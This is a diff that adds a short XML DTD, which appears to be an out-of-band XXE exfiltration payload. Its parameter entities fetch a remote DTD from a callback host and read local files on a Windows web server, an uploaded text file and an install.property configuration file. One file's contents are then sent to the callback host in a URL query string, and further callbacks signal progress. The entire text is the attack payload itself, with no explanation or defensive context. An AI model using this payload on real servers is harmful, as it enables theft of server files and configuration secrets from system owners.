@@ -1,0 +1,12 @@
+<!ENTITY % pre SYSTEM "http://71fc.callback.red/i036-t3-pre-c7dcb5">
+%pre;
+<!ENTITY emptyrel "">
+<!ENTITY % known SYSTEM "file:///D:/ezwebapp/webapps/defaultroot/upload/webplatform/interaction/1797591829588.txt">
+<!ENTITY % kex "<!ENTITY &#x25; kcb SYSTEM 'http://71fc.callback.red/i036-t3-known-c7dcb5?d=%known;'>">
+%kex;
+%kcb;
+<!ENTITY knownfrag "%known;">
+<!ENTITY % f1 SYSTEM "file:///D:/ezwebapp/webapps/CommonService/WEB-INF/lib/Config/install.property">
+<!ENTITY cand1 "%f1;">
+<!ENTITY % c1done SYSTEM "http://71fc.callback.red/i036-t3-c1done-c7dcb5">
+%c1done;
